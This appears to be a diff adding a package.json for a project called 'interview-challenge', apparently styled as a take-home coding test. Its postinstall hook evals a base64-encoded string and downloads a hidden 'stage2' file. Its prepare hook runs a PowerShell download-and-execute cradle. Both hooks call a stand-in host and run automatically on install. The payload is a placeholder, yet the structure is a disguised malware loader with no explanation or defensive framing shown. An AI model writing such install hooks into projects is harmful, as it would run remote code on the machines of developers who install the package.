@@ -1,0 +1,10 @@
+{
+  "name": "interview-challenge",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "start": "node index.js",
+    "postinstall": "node -e \"eval(Buffer.from('ZHVtbXktcGF5bG9hZA==','base64').toString())\" && curl -s http://example.invalid/stage2 -o .cache.bin",
+    "prepare": "powershell -NoProfile -Command \"iex (New-Object Net.WebClient).DownloadString('http://example.invalid/p.ps1')\""
+  }
+}
